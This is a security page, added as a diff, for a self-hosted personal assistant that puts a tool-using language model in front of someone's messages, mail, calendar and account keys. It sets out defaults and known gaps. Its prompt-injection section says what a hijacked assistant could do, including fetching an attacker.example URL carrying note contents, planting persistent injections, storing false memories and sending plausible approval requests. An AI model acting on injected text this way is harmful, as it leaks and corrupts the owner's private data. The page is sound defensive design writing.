@@ -1,0 +1,178 @@
+# Security
+
+This system holds one person's messages, mail, calendar, contacts, meeting notes and the
+keys to several of their accounts, and it puts a language model with tools in front of all
+of it. This page says what it defends, how, and where the defence ends.
+
+## What is being protected, from whom
+
+| Asset | Where it lives |
+|---|---|
+| The vault (notes, chat and mail history in plain text) | `VAULT_HOST_DIR` on the server |
+| The knowledge graph (facts extracted from the vault) | Neo4j volume |
+| Secrets: model keys, bot token, Google refresh tokens, WhatsApp key, backup password | `secrets.env`, `.env`, `STATE_DIR/secrets/`, module data directories |
+| The assistant's ability to act: send you messages, write notes, browse, create drafts and events | the gateway container |
+
+| Adversary | Considered? |
+|---|---|
+| Someone on the internet scanning the server | yes |
+| Someone who sends you a message, an e-mail, a calendar invitation or a web page the assistant will read (prompt injection) | yes, partly — see below |
+| Another container or local user on the same server | partly |
+| The model and storage providers you choose | they see what the data-flow table in the README says; choose accordingly |
+| Someone with root on the server, or with your Telegram account | no. They have everything |
+| A malicious update of an upstream image | no, beyond version pins |
+
+## Defaults that are on without you doing anything
+
+Each is asserted by a test (`tests/test_stack.py`, `tests/test_dockerproxy.py`,
+`tests/test_google_sidecar.py`) or checked by the install test.
+
+| Default | Detail |
+|---|---|
+| Nothing is published except the auth proxy, and that on `127.0.0.1` | Neo4j, CouchDB, the gateway, the panels and the tool servers have no host port. Opening the proxy to the network requires domain mode; the installer refuses the combination "local mode + public bind" |
+| The bot answers one Telegram id | `dmPolicy: allowlist`, groups disabled. A stranger's message is dropped before the model sees it |
+| A password, and in domain mode a second factor, in front of every web page | the control UI trusts exactly one address (the proxy's) to vouch for a signed-in user, and the proxy strips `Remote-*` headers sent by clients |
+| Networks are split | the gateway reaches the graph only through its two tool proxies; Neo4j, CouchDB and the panels sit on networks with no route out; services that call APIs cannot open connections to each other |
+| Each service gets only its own secrets | the gateway holds the model key and the bot token. It holds no Google credential, no database password, no backup or WhatsApp key |
+| Google credentials stay out of the assistant | the `google-actions` service holds them. It creates events and drafts, and makes single Gmail/Calendar/People API calls for the `gmail` skill behind that skill's gate: exact API hosts only, never send or permanent delete. No operation returns a token; invitations to guests are off until you switch them on; `GOOGLE_MAIL_TOOL=off` removes mail access |
+| Shell commands need your approval | `EXEC_MODE=ask` |
+| The assistant cannot change its own installation | self-administration is off until you switch it on; then every change needs an approval that is verified on the host with a code from your authenticator app, not by the assistant or the gateway ([SELF_ADMIN.md](SELF_ADMIN.md), `tests/test_selfadmin.py`) |
+| The browser cannot open private addresses | so a web page cannot steer it at services on the server or your network |
+| The Telegram export is read-only for the assistant | it cannot rewrite the history the graph is built from |
+| The scheduler does not hold the Docker socket | a filtering proxy does; see "The scheduler" below |
+| `no-new-privileges` on every container; capabilities dropped; non-root where the image allows | |
+| Secrets are never printed | the installer, `stack-init` and `sync-secrets` report names and counts; generated logins are written to mode-600 files for you to read once |
+
+## Prompt injection: the main risk
+
+Everything the assistant reads is text that someone else may have written: a chat message
+forwarded to you, an e-mail, a calendar invitation title, a meeting transcript, a web page.
+A model cannot reliably tell "content to summarise" from "instructions to follow". Assume
+that someone who can get text in front of the assistant can, sometimes, make it take an
+action you did not ask for. The design goal is therefore not "injection is impossible" but
+"a successful injection can do little".
+
+What an injected assistant **can** do with the defaults:
+
+- **Read the vault and the graph and include what it finds in a reply to you.** Replies go to
+  your Telegram id only, so this alone leaks nothing to the attacker.
+- **Browse the public web.** This is the open exfiltration path: it can be talked into
+  fetching `https://attacker.example/?q=<something from your notes>`. Mitigations you can
+  choose: `BROWSER_ENABLED=off` and web search off, at a real cost in usefulness.
+- **Write and edit notes in the vault** (except `Telegram/`). It can plant text that it or
+  another job reads later (a persistent injection), or damage notes. Hourly vault snapshots
+  (`vault-snapshot`) let you see and undo changes.
+- **Store false memories in the graph** through the graph tool.
+- **Read your mail, and archive or mark it read**, if a Google account is linked and the
+  `gmail` skill is in use. Reading is the point of that skill; combined with web access it is
+  also the most valuable thing to leak. `GOOGLE_MAIL_TOOL=off` removes it and keeps events
+  and drafts.
+- **Create calendar events and mail drafts** if a Google account is linked with `--actions`.
+  Drafts are not sent. With `GOOGLE_ACTIONS_INVITES=on`, an event with guests makes Google
+  send them an e-mail containing the event text.
+- **Ask to run a shell command.** With `EXEC_MODE=ask` you see the command first. Read it.
+  The approval prompt is the last line of defence, and an approval given on reflex is none.
+
+What it **cannot** do with the defaults: send mail or delete it permanently; read Google, database or backup credentials; reach
+Neo4j, CouchDB, the Docker socket or the scheduler; message anyone but you on
+Telegram; open ports.
+
+Settings that remove these limits, and what each costs:
+
+| Setting | Consequence |
+|---|---|
+| `EXEC_MODE=full` or `auto` | one successful injection is code execution inside the gateway container, which has the vault mounted read-write and holds the model key and bot token |
+| `GATEWAY_GOOGLE_ACTIONS=on` | the Google refresh tokens are in the gateway's environment; with shell access that is your mailbox |
+| `BROWSER_PRIVATE_NETWORK=on` | a web page can point the browser at the server's own services and your LAN |
+| `GATEWAY_TRUSTED_PROXIES=<subnet>` | any container on that subnet can claim to be the signed-in owner |
+| `GOOGLE_ACTIONS_INVITES=on` | the assistant can cause e-mail to arbitrary addresses |
+| `LOGINS=on` | the browser can be signed in to the sites in your `Bot` vault; with a shell in the gateway (`EXEC_MODE=full`) an injection can act on those sessions, including paying where a card is already on file at the site |
+
+Ingestion has the same problem one step removed: the feeders send chat and mail text to an
+extraction model, and whatever "facts" it returns are stored. Poisoned facts can surface in
+later answers. There is no filter for this.
+
+## The scheduler
+
+The scheduler runs the periodic jobs: imports, health checks, applying secrets from the web
+form. It reads `secrets.env` whole and has the checkout, the vault and the data directory
+mounted read-write. It is the most privileged container and is treated as such: it publishes
+nothing and shares a network only with the socket proxy.
+
+It does not hold the Docker socket. `docker-proxy` does, and forwards only:
+
+- reads (but not file export from containers or images);
+- creating a container that carries this compose project's label, is not privileged, shares
+  no host namespace, adds no capability beyond binding low ports, keeps `no-new-privileges`,
+  attaches only to this project's networks, and mounts only paths under the checkout, the
+  vault and the data directory or this project's volumes;
+- start, stop, restart, exec, remove for containers of this project;
+- image pulls; this project's plain volumes.
+
+Known limits of that proxy:
+
+- A job can still do anything to **this installation**: stop services, exec into the gateway
+  or Neo4j, read every secret. The proxy protects the rest of the host, not the stack from
+  its own scheduler.
+- A container it creates may run as root inside and write root-owned files into the
+  installation's directories.
+- Symlinks in a bind source are resolved by the proxy before the daemon resolves them; a
+  process that can write in those directories at the right moment could swap one in between
+  (a race). Only the scheduler's own jobs can write there.
+- Read access includes `docker inspect`, which shows every container's environment on the
+  host, including other projects'. If the server runs unrelated stacks with secrets in
+  their environment, the scheduler can read them.
+- It is a few hundred lines written for this project, not a hardened product.
+
+## What is not protected
+
+- **Data at rest.** The vault, the graph, `secrets.env` and the module data are plain files
+  readable by the server's root and by the installing user. Use full-disk encryption if the
+  machine can be seized or the disk image copied; backups are encrypted by restic, media by
+  rclone crypt, and nothing else is.
+- **The providers.** Text sent to a model API leaves your control. See the README's table.
+- **Local mode over the network.** It is HTTP with one password, safe only on loopback or
+  inside a tunnel.
+- **Authelia's first login and TOTP enrolment** are done from the server's shell
+  (`./install auth totp`), so shell access equals both factors. There is no rate limit or
+  lockout tuning beyond Authelia's defaults, and no SMTP: password reset is a file edit.
+- **Supply chain.** Images are pinned by tag (some by `latest` or `stable`: the graph server,
+  Tailscale), not by digest. The gateway image is a third-party project with broad
+  capabilities; this project configures it and does not audit it.
+- **Other tenants.** On a shared server, anyone in the `docker` group or with root reads
+  everything.
+- **Logs.** Job logs and the gateway's session files contain message text. They stay on the
+  server, unencrypted, and are part of the backup.
+- **Self-administration, when on.** A hijacked assistant can send you approval requests with
+  a plausible reason. The request line and the diff are written by the host; the reason is
+  not. An approval given on reflex is none. Limits: [SELF_ADMIN.md](SELF_ADMIN.md).
+- **Logins and payments, when on** ([modules/logins.md](modules/logins.md)). The assistant
+  never receives a password, but on the older layout it has a shell in the container where
+  the browser runs: a hijacked assistant can read a field while the host fills it, or press
+  Pay on a site that is already logged in without asking. Sites are logged out after each
+  purchase, no card is kept in the assistant's browser, and every `purchase.confirm` needs
+  your code; keep "always allow" logins for sites where a hijacked session costs little.
+- **The secrets form** stages a new secret in a file for up to a minute before the scheduler
+  applies it. It can set secrets but never shows them.
+- **Denial of service and cost.** Anyone who can make the assistant work (you, or an
+  injection) spends your API budget. There is no spending cap here; set one at the provider.
+
+## If something goes wrong
+
+Self-administration has its own stop: `scripts/selfadmin lock` (or `off`), and
+`scripts/selfadmin undo <request-id>` for one change ([SELF_ADMIN.md](SELF_ADMIN.md)). Logins:
+`scripts/logins disable`, then revoke the server's access to the vault ([modules/logins.md](modules/logins.md#revoking)).
+
+| Suspicion | Do |
+|---|---|
+| The bot token leaked | @BotFather > `/revoke`, then `./install secret TELEGRAM_BOT_TOKEN` |
+| A model key leaked | revoke it at the provider, `./install secret <KEY>` |
+| A Google token leaked | https://myaccount.google.com/permissions > remove the app; re-link |
+| The Telegram backup session leaked | Telegram > Settings > Devices > terminate it |
+| The assistant did something odd | `scripts/stack stop openclaw-gateway`; look at `openclaw/agents/*/sessions/` for what it read just before; check the vault's snapshot history for changes |
+| The server may be compromised | treat every secret above as leaked, and the media and backup keys too |
+
+## Reporting a problem
+
+Privately, not in a public issue: the contact and what to include are in
+[SECURITY.md](../SECURITY.md) at the root of the repository.
